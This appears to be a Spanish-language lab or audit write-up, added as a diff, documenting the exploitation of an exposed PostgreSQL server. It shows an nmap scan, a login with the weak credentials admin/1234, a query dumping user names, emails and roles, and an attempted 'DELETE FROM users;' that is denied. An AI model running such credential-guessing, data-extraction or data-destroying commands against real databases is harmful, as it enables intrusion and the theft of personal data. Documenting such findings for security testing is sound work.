@@ -1,0 +1,49 @@
+# ========================================================================
+# VULN-PG-01 — Descubrimiento y explotacion de PostgreSQL expuesto
+# ========================================================================
+
+$ # FASE 1 (descubrimiento): escanear los puertos del objetivo con nmap.
+$ nmap -sV -p 1-10000 192.168.0.7
+
+Nmap scan report for objetivo-lab (192.168.0.7)
+Host is up (0.000060s latency).
+PORT     STATE SERVICE    VERSION
+5432/tcp open  postgresql PostgreSQL DB 9.6.0 or later
+8000/tcp open  http-alt   gunicorn
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 117.41 seconds
+
+# Hallazgo clave: 5432/tcp OPEN -> PostgreSQL esta expuesto a la red.
+# En una instalacion correcta esa base NO deberia ser visible desde fuera.
+
+$ # FASE 2 (acceso): probar credenciales debiles. "admin/1234" es trivial
+$ #   y ademas se puede obtener crackeando el hash filtrado de la tabla users.
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "\du"
+
+                                 List of roles
+    Role name     |                         Attributes                         
+------------------+------------------------------------------------------------
+ admin            | 
+ mercadolab_app   | 
+ mercadolab_owner | 
+ postgres         | Superuser, Create role, Create DB, Replication, Bypass RLS
+
+# Acceso conseguido: el rol admin con la contrasena 1234. Ya estamos dentro.
+
+$ # FASE 3 (impacto): extraer datos sensibles sin pasar por la aplicacion.
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "SELECT id,name,email,role FROM users;"
+
+ id |       name        |        email        |  role  
+----+-------------------+---------------------+--------
+  1 | Ana Coleccionista | buyer@demo.invalid  | buyer
+  2 | Estudio Norte     | seller@demo.invalid | seller
+  3 | Administración    | admin@demo.invalid  | admin
+(3 rows)
+
+
+$ # El rol es de SOLO LECTURA: un intento de escritura se deniega.
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "DELETE FROM users;"
+ERROR:  permission denied for table users
+
+# Aun siendo solo lectura, la fuga de usuarios, correos, roles y facturas
+# ya es un impacto real: datos personales accesibles desde cualquier maquina.
